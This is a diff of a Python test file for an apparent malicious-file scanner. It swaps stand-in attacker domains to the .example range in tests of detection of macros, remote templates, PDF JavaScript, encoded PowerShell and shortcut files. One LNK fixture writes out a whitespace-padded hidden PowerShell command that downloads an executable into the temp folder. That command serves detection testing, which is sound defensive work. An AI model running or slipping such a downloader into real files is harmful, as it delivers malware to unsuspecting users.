@@ -77,13 +77,13 @@ def test_vba_macro() -> None:
     result = run(fs.vba_source(), "Module1.bas")
     assert "file.macro_autoexec_suspicious" in ids(result)
     assert result.code_preview and "AutoOpen" in result.code_preview
-    assert "https://dl.evil-cdn.net/payload.exe" in result.iocs
+    assert "https://dl.evil-cdn.example/payload.exe" in result.iocs
 
 
 def test_remote_template_injection() -> None:
     result = run(fs.remote_template_docx(), "invoice.docx")
     assert "file.office_external_reference" in ids(result)
-    assert "https://templates.evil-cdn.net/t.dotm" in result.iocs
+    assert "https://templates.evil-cdn.example/t.dotm" in result.iocs
     assert not any("openxmlformats" in i for i in result.iocs)  # schema noise dropped
 
 
@@ -97,7 +97,7 @@ def test_pdf_javascript_in_compressed_stream(obfuscated: bool) -> None:
     found = ids(result)
     assert {"file.pdf_javascript", "file.pdf_auto_action"} <= found
     assert ("file.pdf_name_obfuscation" in found) is obfuscated
-    assert "https://pdf-phish.evil-cdn.net/login" in result.iocs
+    assert "https://pdf-phish.evil-cdn.example/login" in result.iocs
     assert result.code_preview and "app.alert" in result.code_preview
 
 
@@ -114,14 +114,14 @@ def test_batch_with_encoded_powershell() -> None:
         "file.lolbin_abuse",
         "file.script_downloader",
     } <= found
-    assert "https://stage2.evil-cdn.net/a.ps1" in result.iocs  # found in the decoded layer
+    assert "https://stage2.evil-cdn.example/a.ps1" in result.iocs  # found in the decoded layer
     assert "198.51.100.20" not in result.iocs  # documentation range: not public
 
 
 def test_lnk_launching_powershell() -> None:
     data = fs.lnk(
         "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
-        " " * 260 + "-w hidden -c iwr https://lnk.evil-cdn.net/x -o $env:TEMP\\x.exe",
+        " " * 260 + "-w hidden -c iwr https://lnk.evil-cdn.example/x -o $env:TEMP\\x.exe",
         icon="C:\\Users\\Public\\invoice.pdf",
     )
     result = run(data, "Invoice.pdf.lnk")
